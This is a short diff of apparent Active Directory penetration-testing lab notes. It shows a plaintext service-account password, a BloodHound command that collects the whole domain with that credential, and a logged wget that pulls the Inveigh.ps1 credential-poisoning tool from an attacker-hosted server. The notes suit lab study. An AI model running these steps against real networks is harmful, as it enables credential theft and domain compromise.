@@ -982,3 +982,17 @@ mssqlsvc:Sup3rS3cur3maY5ql$3rverE
 sudo bloodhound-ce-python -u 'mssqlsvc' -p 'Sup3rS3cur3maY5ql$3rverE' -ns 172.16.7.3 -d inlanefreight.local -c all --zip
 
 ```
+
+```
+$wget http://10.10.15.242:8000/Inveigh.ps1 
+--2026-11-30 09:29:25--  http://10.10.15.242:8000/Inveigh.ps1
+Connecting to 10.10.15.242:8000... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 303194 (296K) [application/octet-stream]
+Saving to: ‘Inveigh.ps1’
+
+Inveigh.ps1                  100%[==============================================>] 296.09K  1.14MB/s    in 0.3s    
+
+2026-11-30 09:29:26 (1.14 MB/s) - ‘Inveigh.ps1’ saved [303194/303194]
+
+```
